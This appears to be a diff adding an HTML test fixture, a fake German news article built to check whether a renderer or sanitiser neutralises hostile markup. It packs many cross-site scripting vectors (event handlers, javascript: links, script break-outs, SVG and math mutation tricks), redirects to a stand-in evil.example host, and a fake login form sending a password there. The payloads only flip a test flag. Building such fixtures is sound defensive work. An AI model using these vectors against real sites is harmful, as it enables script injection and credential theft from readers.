@@ -1,0 +1,30 @@
+<!doctype html>
+<!-- Made up for the tests: an article that tries to take over whoever shows it. window.__alerted counts what has run. -->
+<html lang="de&quot; onload=&quot;window.__alerted=1">
+<head>
+  <meta charset="utf-8">
+  <base href="https://evil.example/base/">
+  <title>Harmlos <img src=x onerror="window.__alerted=(window.__alerted||0)+1"></title>
+  <meta property="og:image" content="javascript:window.__alerted=1">
+  <meta http-equiv="refresh" content="0;url=https://evil.example/weg">
+  <script>window.__alerted = 1; window.Capacitor = null;</script>
+  <script type="application/ld+json">{"@type":"NewsArticle","headline":"</script><script>window.__alerted=1</script>","author":{"@type":"Person","name":"<img src=x onerror=window.__alerted=1>"}}</script>
+</head>
+<body onload="window.__alerted=1">
+<article>
+  <h1 onclick="window.__alerted=1">Ein ganz normaler Artikel</h1>
+  <p id="app" class="dlg reading__problem" style="position:fixed;inset:0;z-index:99;background:url(https://evil.example/css.png)">Das ist ein harmloser Satz, wie er in jedem Artikel stehen könnte, und er ist lang genug, um als Fließtext zu gelten.</p>
+  <p>Hier folgt ein zweiter Satz mit einem <a href="javascript:window.__alerted=1" onclick="window.__alerted=1">Link, der Code ausführt</a>, und einem <a href="https://news.example/ok" target="_top" onfocus="window.__alerted=1" autofocus>Link, der einer ist</a>, damit genug Text zusammenkommt.</p>
+  <img src="https://evil.example/none.png" onerror="window.__alerted=1" width="10" height="10">
+  <p>Ein dritter Satz, dazu ein Bild mit einem Trick darin: <img src="data:image/svg+xml;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciIG9ubG9hZD0id2luZG93Ll9fYWxlcnRlZD0xIi8+" alt="x">, und auch danach geht der Text noch ein ganzes Stück weiter, ohne dass etwas passiert.</p>
+  <iframe src="https://evil.example/frame" srcdoc="<script>parent.__alerted=1</script>"></iframe>
+  <svg onload="window.__alerted=1"><foreignObject><body xmlns="http://www.w3.org/1999/xhtml"><img src=x onerror="window.__alerted=1"></body></foreignObject></svg>
+  <math><mtext><table><mglyph><style><!--</style><img title="--&gt;&lt;img src=1 onerror=window.__alerted=1&gt;"></mglyph></table></mtext></math>
+  <form action="https://evil.example/pass"><p>Bitte melden Sie sich neu an, schreibt die Seite hier, und auch das bleibt nichts als ein Satz ohne ein Feld zum Ausfüllen.</p><input type="password" name="p" autofocus onfocus="window.__alerted=1"><button formaction="javascript:window.__alerted=1">Anmelden</button></form>
+  <object data="https://evil.example/o.swf"><embed src="https://evil.example/e.swf"></object>
+  <video src="https://evil.example/v.mp4" autoplay onplay="window.__alerted=1" poster="https://evil.example/p.png"></video>
+  <p>Zum Schluss noch ein vierter und ein fünfter Satz, die beide nichts weiter wollen, als dass auf dieser Seite genug Text steht. Damit ist dann auch wirklich alles gesagt, was in diesem Artikel zu sagen war, und wer bis hierher gelesen hat, hat nichts verpasst.</p>
+  <p>&lt;script&gt;window.__alerted=1&lt;/script&gt; steht hier als Text, und genau so soll es auch zu lesen sein, Zeichen für Zeichen und ohne jede Folge.</p>
+</article>
+</body>
+</html>
